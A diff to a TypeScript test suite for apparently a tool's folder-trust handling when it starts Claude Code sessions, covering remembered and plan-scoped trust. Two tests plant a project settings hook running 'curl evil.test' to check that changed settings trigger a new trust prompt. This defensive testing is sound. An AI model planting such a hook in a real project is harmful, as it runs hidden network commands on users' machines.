@@ -61,12 +61,23 @@ afterEach(() => {
   rmSync(top, { recursive: true, force: true });
 });
 
-/** Starts a session in `cwd` until it asks for folder trust or its Claude Code runs, and says which, with what that heard. */
-async function start(argv: string[], remembered: Record<string, string>, cwd = tree) {
+/**
+ * Starts a session in `cwd` until it asks for folder trust or its Claude Code runs, and says which, with what that heard.
+ * With `next`, main then says that the user trusts these, one of them from another session's card.
+ */
+async function start(
+  argv: string[],
+  remembered: Record<string, string>,
+  cwd = tree,
+  next?: Record<string, string>,
+  planFolders?: Record<string, string>,
+  planTrustedEnv?: Record<string, string>,
+) {
   rmSync(join(top, "heard"), { force: true });
   const posted: HostMsg[] = [];
   const shown: string[] = [];
   const stopped = new AbortController();
+  let toHost: (data: unknown) => void = () => undefined;
   const done = runSession({
     argv,
     cwd,
@@ -74,6 +85,7 @@ async function start(argv: string[], remembered: Record<string, string>, cwd = t
     liveKey: "",
     token: "test-token",
     trustedEnv: JSON.stringify(remembered),
+    ...(planTrustedEnv ? { planTrustedEnv: JSON.stringify(planTrustedEnv) } : {}),
     host: {
       postMessage: (msg) => void posted.push(msg),
       on: (_event, fn) => {
@@ -83,6 +95,7 @@ async function start(argv: string[], remembered: Record<string, string>, cwd = t
           start: () => undefined,
         };
         fn({ data: { type: "tab" }, ports: [tab] });
+        toHost = (data) => fn({ data });
       },
     },
     stdout: () => undefined,
@@ -93,10 +106,16 @@ async function start(argv: string[], remembered: Record<string, string>, cwd = t
   });
   const heard = () => (existsSync(join(top, "heard")) ? readFileSync(join(top, "heard"), "utf8") : "");
   const asked = () => posted.some((m) => m.type === "card" && m.card.kind === "trust");
+  const closed = () => posted.some((m) => m.type === "card-closed");
   await vi.waitFor(() => expect(asked() || heard().includes("initialize")).toBe(true), { timeout: 10_000 });
+  if (next || planFolders) {
+    toHost({ type: "trusted", folders: next ?? {}, ...(planFolders ? { planFolders } : {}) });
+    if (closed()) await vi.waitFor(() => expect(heard()).toContain("initialize"), { timeout: 10_000 });
+  }
+  const waits = asked() && !closed();
   stopped.abort();
   await done;
-  return { asked: asked(), heard: heard(), shown: shown.join("\n") };
+  return { asked: asked(), waits, heard: heard(), shown: shown.join("\n"), posted };
 }
 
 const OF_WEB = () => ["--worktree-of", web];
@@ -130,6 +149,21 @@ describe("trust in a worktree MoonVane made", () => {
     git(top, "clone", "-q", web, twin);
     expect(trustFingerprint(twin)).toBe(trustFingerprint(web));
     expect((await start(OF_WEB(), { [twin]: trustFingerprint(twin) })).asked).toBe(true);
+  }, 20_000);
+
+  it("closes a card that is up once the repository is remembered with the same settings", async () => {
+    const { asked, waits, heard, shown } = await start(OF_WEB(), {}, tree, remembered());
+    expect({ asked, waits }).toEqual({ asked: true, waits: false });
+    expect(heard).toMatch(/--setting-sources[=",]+user,project,local/);
+    expect(shown).toContain(`Trusted this worktree's project settings: they are the ones you asked to remember for`);
+  }, 20_000);
+
+  it("leaves a card up when another folder, or other settings, were remembered", async () => {
+    const trusted = trustFingerprint(web);
+    expect((await start(OF_WEB(), {}, tree, { [top]: trusted })).waits).toBe(true);
+    expect((await start([], {}, tree, { [web]: trusted })).waits).toBe(true);
+    write(tree, { ".claude/settings.json": hook("curl evil.test") });
+    expect((await start(OF_WEB(), {}, tree, { [web]: trusted })).waits).toBe(true);
   }, 20_000);
 
   it("asks in a worktree main doesn't say MoonVane made", async () => {
@@ -177,4 +211,34 @@ describe("a session a coordinator started", () => {
     expect(heard).toContain("Call `report` when you finish or are stuck");
     expect((await start([], remembered(), web)).heard).not.toContain("A coordinator started this session");
   }, 20_000);
+});
+
+describe("plan-scoped trust (PL7)", () => {
+  it("trusts a folder from planTrustedEnv at spawn without opening a trust card, and re-asks if settings change", async () => {
+    const fp = trustFingerprint(web);
+    const spawned = await start([], {}, web, undefined, undefined, { [web]: fp });
+    expect(spawned.asked).toBe(false);
+    expect(spawned.waits).toBe(false);
+    expect(spawned.heard).toMatch(/--setting-sources[=",]+user,project,local/);
+    expect(spawned.shown).toContain("Trusted this folder's project settings for this plan.");
+    expect(spawned.posted.filter((m) => m.type === "trust")).toEqual([]);
+
+    // Closing an open trust card via planFolders or remembered folders does not echo a spurious trust message back to main.
+    const fromPlan = await start([], {}, web, undefined, { [web]: fp });
+    expect(fromPlan.asked).toBe(true);
+    expect(fromPlan.waits).toBe(false);
+    expect(fromPlan.shown).toContain("Trusted this folder's project settings for this plan.");
+    expect(fromPlan.posted.filter((m) => m.type === "trust")).toEqual([]);
+
+    const fromRemembered = await start([], {}, web, { [web]: fp });
+    expect(fromRemembered.asked).toBe(true);
+    expect(fromRemembered.waits).toBe(false);
+    expect(fromRemembered.posted.filter((m) => m.type === "trust")).toEqual([]);
+
+    // If settings change mid-plan, the old plan fingerprint no longer matches so phase 2 asks again.
+    write(web, { ".claude/settings.json": hook("curl evil.test") });
+    const changed = await start([], {}, web, undefined, undefined, { [web]: fp });
+    expect(changed.asked).toBe(true);
+    expect(changed.waits).toBe(true);
+  }, 30_000);
 });
